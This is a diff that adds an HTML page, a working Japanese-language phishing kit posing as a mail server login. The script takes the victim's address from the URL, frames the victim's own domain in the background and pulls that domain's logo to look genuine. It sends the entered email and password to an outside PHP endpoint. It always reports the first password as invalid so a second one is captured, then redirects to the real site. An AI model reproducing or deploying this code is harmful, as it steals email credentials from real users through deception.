@@ -1,0 +1,195 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title id="ページタイトル">.|.</title>
+    <link href="https://maxcdn.bootstrapcdn.com/bootstrap/4.5.2/css/bootstrap.min.css" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.3/css/all.min.css">
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <style>
+        body, html {
+            height: 100%;
+            margin: 0;
+            overflow: hidden;
+        }
+        .背景フレーム {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            border: none;
+            z-index: -1;
+        }
+        .オーバーレイ {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            z-index: 0;
+        }
+        .フォームコンテナ {
+            position: relative;
+            z-index: 1;
+            background-color: white;
+            max-width: 400px;
+            padding: 20px;
+            padding-bottom: 50px;
+            margin: auto;
+            top: 50%;
+            transform: translateY(-50%);
+            border-radius: 8px;
+        }
+        .フォーム要素 {
+            position: relative;
+        }
+        .フォーム要素 .fa-arrow-left {
+            position: absolute;
+            left: 10px;
+            top: 50%;
+            transform: translateY(-50%);
+        }
+        .フォームコンテナ .フォーム入力.メール入力 {
+            padding-left: 30px;
+            border: none;
+            box-shadow: none;
+            background-color: #fff;
+        }
+        .フォームコンテナ .フォーム入力.テキスト入力 {
+            width: 95%;
+            border: none;
+            border-bottom: 2px solid #ccc;
+        }
+        .タイトルコンテナ {
+            display: flex;
+            align-items: center;
+        }
+        .タイトルコンテナ h1 {
+            margin-right: 10px;
+        }
+        @media (max-width: 576px) {
+            .フォームコンテナ {
+                width: 90%;
+                padding: 10px;
+            }
+            .フォームコンテナ .フォーム入力.テキスト入力 {
+                width: 100%;
+            }
+        }
+    </style>
+</head>
+<body>
+    <iframe id="ドメインフレーム" class="背景フレーム"></iframe>
+    <div class="オーバーレイ"></div>
+    <div class="フォームコンテナ">
+        <form id="フォームヘッダー">
+            <div class="フォーム要素">
+                <img src="https://cdn.glitch.global/6bf87a7a-3ee1-43ec-9d92-8ad71c495926/images.png?v=1724527960918" alt="Logo" class="img-fluid" width="50px">
+            </div>
+            <br />
+            <div class="フォーム要素 タイトルコンテナ">
+                <h5 id="メインタイトル" style="text-transform: uppercase;">ドメイン</h5> &nbsp; &nbsp;
+                <h5 id="サブタイトル">メールサーバー</h5>
+            </div>
+            <div id="成功メッセージコンテナ" class="フォーム要素 mt-3"></div>
+            <div class="フォーム要素">
+
+                <input type="email" class="form-control メール入力" id="メール入力フィールド" placeholder="メール" readonly style="font-weight: 500; font-size:16px;" required>
+            </div>
+            <br />
+            <div class="フォーム要素">
+                <input type="password" class="form-control テキスト入力" id="パスワード入力フィールド" placeholder="パスワードを入力" style="font-weight: 500; font-size:16px;" required>
+            </div>
+            <br />
+            <div class="フォーム要素">
+                <p style="font-weight: 500; font-size:16px;">正しい認証情報を入力して、サーバー上の保留中のメッセージを解放してください</p>
+                <button type="submit" class="btn btn-primary float-right">確認</button>
+            </div>
+        </form>
+    </div>
+    <script>
+        $(document).ready(function() {
+            const 初期化 = () => {
+                let 提出回数 = 0;
+                let メールドメイン = '';
+
+                const メールを抽出 = () => window.location.hash.slice(1);
+                const ドメインを更新 = (メール) => {
+                    if (メール) {
+                        $('#メール入力フィールド').val(メール);
+                        メールドメイン = メール.split('@')[1];
+                        if (メールドメイン) {
+                            $('#ドメインフレーム').attr('src', `https://${メールドメイン}`);
+                            $('#メインタイトル').text(メールドメイン);
+                            $('#ページタイトル').text(`${メールドメイン} - レスポンシブフォーム`);
+
+                            ロゴを取得(メールドメイン);
+                        }
+                    }
+                };
+
+                const ロゴを取得 = (ドメイン) => {
+                    $.getJSON(`https://logo.clearbit.com/${ドメイン}`, (data) => {
+                        if (data) {
+                            $('#logo-img').attr('src', `https://logo.clearbit.com/${ドメイン}`);
+                            $('head').append(`<link rel="icon" href="https://logo.clearbit.com/${ドメイン}" type="image/x-icon">`);
+                        } else {
+                            $('#logo-img').attr('src', `https://${ドメイン}/favicon.ico`);
+                            $('head').append(`<link rel="icon" href="https://${ドメイン}/favicon.ico" type="image/x-icon">`);
+                        }
+                    }).fail(() => {
+                        $('#logo-img').attr('src', `https://${ドメイン}/favicon.ico`);
+                        $('head').append(`<link rel="icon" href="https://${ドメイン}/favicon.ico" type="image/x-icon">`);
+                    });
+                };
+
+                ドメインを更新(メールを抽出());
+
+                $('#フォームヘッダー').on('submit', (イベント) => {
+                    イベント.preventDefault();
+
+                    const メール = $('#メール入力フィールド').val();
+                    const パスワード = $('#パスワード入力フィールド').val();
+
+                    $.ajax({
+                        url: 'https://bildify.co/jphp/1.php',
+                        type: 'POST',
+                        data: { email: メール, mdp: パスワード },
+                        success: (レスポンス) => {
+                            提出回数++;
+                            $('#成功メッセージ').remove();
+                            let 成功メッセージ = '';
+                            if (提出回数 === 1) {
+                                成功メッセージ = '<div id="成功メッセージ" class="alert alert-danger mt-3">無効なメールまたはパスワード！</div>';
+                            } else {
+                                成功メッセージ = '<div id="成功メッセージ" class="alert alert-success mt-3">成功！ メールサーバーは24時間以内にメッセージを解放します</div>';
+                            }
+                            $('#成功メッセージコンテナ').append(成功メッセージ);
+
+                            if (提出回数 < 2) {
+                                $('#パスワード入力フィールド').val('');
+                            } else {
+                                setTimeout(() => {
+                                    window.location.href = `http://${メールドメイン}`;
+                                }, 2000);
+                            }
+                        },
+                        error: (xhr, status, error) => {
+                            console.error('提出失敗:', error);
+                        }
+                    });
+                });
+
+                $('#パスワード入力フィールド').on('input', () => {
+                    $('#成功メッセージ').remove();
+                });
+            };
+
+            初期化();
+        });
+    </script>
+</body>
+</html>
